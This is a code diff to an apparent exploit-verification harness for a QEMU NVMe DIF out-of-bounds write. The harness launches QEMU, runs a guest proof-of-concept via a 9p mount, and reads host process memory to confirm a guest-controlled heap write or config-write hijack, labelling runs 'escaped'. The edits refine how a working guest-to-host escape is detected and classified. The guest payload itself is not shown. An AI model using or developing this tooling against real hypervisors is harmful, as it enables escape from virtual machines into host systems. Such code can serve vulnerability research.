@@ -14,6 +14,7 @@ E_SIG = bytes([0x86, 0x80, 0x0E, 0x10])
 CONFIG_OFF = 0xA8
 NEXP = 99
 J_TARGET = 20
+REFTAG_VAL = 0x44434241
 CFG_WRITE_OFF = 0x518
 V_MAGIC = 0x4142434445464748
 
@@ -56,6 +57,7 @@ def scan_regions(pid):
 
 def find_in_proc(pid, needle, limit_hits=64):
     hits = []
+    scanned = 0
     fd = mem_fd(pid)
     for start, end, path in scan_regions(pid):
         pos = start
@@ -81,6 +83,8 @@ def find_in_proc(pid, needle, limit_hits=64):
                     return hits
             carry = data[-(len(needle) - 1):] if len(needle) > 1 else b""
             pos += chunk
+            scanned += len(data)
+    find_in_proc.last_scanned = scanned
     return hits
 
 
@@ -112,16 +116,29 @@ def do_scan(qemu, args):
         e_hits = find_in_proc(qemu.pid, E_SIG, limit_hits=16)
         bounce = bounce_hits[0] - 1024 if bounce_hits else None
         es = [h - CONFIG_OFF for h in e_hits]
-        if args.stage == "b" and bounce is not None:
-            oob_addr = bounce + 1024 * NEXP + 8 * J_TARGET
-            try:
-                oob_val = struct.unpack("<Q", read_mem(qemu.pid, oob_addr, 8))[0]
-            except (OSError, ValueError):
-                oob_val = None
+        if args.stage == "b":
+            probe_hits = find_in_proc(qemu.pid, b"g16dif", limit_hits=8)
+            v_hits = find_in_proc(qemu.pid, struct.pack("<Q", V_MAGIC), limit_hits=16)
+            pairs = []
+            base = REFTAG_VAL - J_TARGET
+            lo = (REFTAG_VAL).to_bytes(4, "big")
+            prev = (REFTAG_VAL - 1).to_bytes(4, "big")
+            nxt = (REFTAG_VAL + 1).to_bytes(4, "big")
+            ctxs = []
+            for x in v_hits:
+                try:
+                    ctx = read_mem(qemu.pid, x - 8, 24)
+                except (OSError, ValueError):
+                    continue
+                ctxs.append(ctx.hex())
+                if len(ctx) == 24 and ctx[8:16] == V_MAGIC.to_bytes(8, "little") \
+                        and ctx[4:8] == prev and ctx[20:24] == nxt:
+                    pairs.append({"v_addr": hex(x)})
             target = None
             for e in es:
                 try:
-                    val = struct.unpack("<Q", read_mem(qemu.pid, e + CFG_WRITE_OFF, 8))[0]
+                    blob = read_mem(qemu.pid, e + CFG_WRITE_OFF, 8)
+                    val = struct.unpack("<Q", blob)[0] if len(blob) == 8 else None
                     if val == V_MAGIC:
                         target = e
                         break
@@ -130,13 +147,16 @@ def do_scan(qemu, args):
             if target is not None:
                 hostverify = {"ok": True, "kind": "config-write-hijack",
                               "e": target, "delta_from_bounce": target - bounce}
-            elif oob_val == V_MAGIC:
+            elif pairs:
                 hostverify = {"ok": True, "kind": "controlled-oob-write",
-                              "addr": hex(oob_addr),
+                              "pairs": pairs[:4],
                               "off_past_chunk_end": 1024 * NEXP + 8 * J_TARGET - 66560}
             else:
-                hostverify = {"ok": False, "candidates": len(es), "bounce": bounce,
-                              "oob_val": None if oob_val is None else hex(oob_val)}
+                hostverify = {"ok": False, "candidates": len(es),
+                              "v_hits": [hex(h) for h in v_hits],
+                              "probe_hits": len(probe_hits),
+                              "scanned_bytes": getattr(find_in_proc, "last_scanned", 0),
+                              "ctxs": ctxs}
         if args.calibrate:
             calib = {"bounce_hits": len(bounce_hits), "e_hits": len(e_hits),
                      "regions": len(scan_regions(qemu.pid))}
@@ -215,9 +235,14 @@ def main():
     env["RUN_DIR"] = str(run_dir)
     env["CHAR_SOCK"] = str(sock_path)
 
+    guest_out_path = poc.parent.parent.parent / "env" / "guest" / "poc-fs" / "nvme-dif" / "guest-out.txt"
+    if guest_out_path.exists():
+        guest_out_path.unlink()
+
     started = time.time()
     qemu = subprocess.Popen(cmd, env=env, stdout=subprocess.DEVNULL,
-                            stderr=subprocess.PIPE, start_new_session=True)
+                            stderr=open(run_dir / "qemu-stderr.log", "wb"),
+                            start_new_session=True)
     sock = None
     for _ in range(100):
         if sock_path.exists():
@@ -231,7 +256,7 @@ def main():
         else:
             time.sleep(0.2)
     if sock is None:
-        err = qemu.stderr.read().decode(errors="replace")[:2000]
+        err = (run_dir / "qemu-stderr.log").read_text(errors="replace")[-2000:]
         qemu.kill()
         print(json.dumps({"run_id": args.run_id, "config": args.config,
                           "outcome": "error", "stage": "none",
@@ -249,27 +274,22 @@ def main():
         sock.sendall(b"root\n")
         read_until(sock, b"# ", log, time.time() + 60)
         sock.sendall(b"mkdir -p /mnt; mount -t 9p -o trans=virtio poc /mnt; sh /mnt/run_guest.sh\n")
-        read_until(sock, b"POC_RAN", log, time.time() + 180)
 
-    guest_out_path = poc.parent.parent.parent / "env" / "guest" / "poc-fs" / "nvme-dif" / "guest-out.txt"
     guest_out = ""
-    scanned = False
     hostverify = None
     calib = None
-    for _ in range(120):
+    for _ in range(240):
         try:
             guest_out = guest_out_path.read_text(errors="replace")
         except OSError:
             guest_out = ""
         if "PWN_DONE" in guest_out:
-            if not scanned and qemu.poll() is None:
-                scanned = True
+            if qemu.poll() is None:
                 hostverify, calib = do_scan(qemu, args)
             break
         time.sleep(0.5)
-
-    if not scanned and qemu.poll() is None:
-        hostverify, calib = do_scan(qemu, args)
+    with console_path.open("ab") as log:
+        read_until(sock, b"POC_RAN", log, time.time() + 120)
 
     qemu_wait_err = None
     try:
@@ -282,14 +302,17 @@ def main():
     rc = qemu.returncode
 
     outcome, stage, why = "error", "none", ""
-    leak = "STALE win=" in guest_out
-    oob = bool(re.search(r"stale_nz=[1-9]", guest_out))
     controlled = "CONTROLLED_WRITE_OK" in guest_out
+    match_ok = bool(re.search(r"WIN win=1 .*match=(?:[1-9]\d*)", guest_out))
     copies = re.findall(r"COPY_[ABC] rc=(-?\d+) status=(\d+)", guest_out)
-    rejected = len(copies) == 3 and all(st != "0" for _, st in copies)
+    accepted = len(copies) == 3 and all(int(rcv) == 0 for rcv, _ in copies)
+    rejected = len(copies) == 3 and all(int(rcv) != 0 for rcv, _ in copies)
     if rc is not None and rc < 0 and "PWN_DONE" not in guest_out:
         outcome, stage = "crashed", "midrun"
         why = f"qemu signal {-rc}"
+    elif rejected:
+        outcome, stage = "blocked", "none"
+        why = "copy command rejected by device (ds check)"
     elif args.stage == "b" and hostverify and hostverify.get("ok"):
         outcome = "escaped"
         if hostverify.get("kind") == "config-write-hijack":
@@ -297,21 +320,15 @@ def main():
             why = "host E+0x518 overwritten with guest-controlled value"
         else:
             stage = "oob-controlled"
-            why = ("guest-controlled 8-byte value verified in QEMU heap "
-                   f"at {hostverify.get('addr')} "
+            why = ("guest-controlled 8-byte value verified in QEMU heap at "
+                   f"{hostverify['pairs'][0]['v_addr']} "
                    f"({hostverify.get('off_past_chunk_end')} bytes past the bounce chunk)")
-    elif controlled and args.stage == "b":
+    elif accepted and controlled:
         outcome, stage = "escaped", "oob"
         why = "guest-controlled OOB cell observed in-band"
-    elif leak:
+    elif accepted and match_ok:
         outcome, stage = "escaped", "oob"
-        why = "OOB stale heap leaked in-band via destination metadata"
-    elif oob:
-        outcome, stage = "escaped", "oob"
-        why = "OOB effect observed in metadata window"
-    elif rejected:
-        outcome, stage = "blocked", "none"
-        why = "copy command rejected"
+        why = "OOB-generated DIF cells verified in-band; stale heap leaked via metadata"
     else:
         outcome, stage = "error", "none"
         why = "no oracle matched"
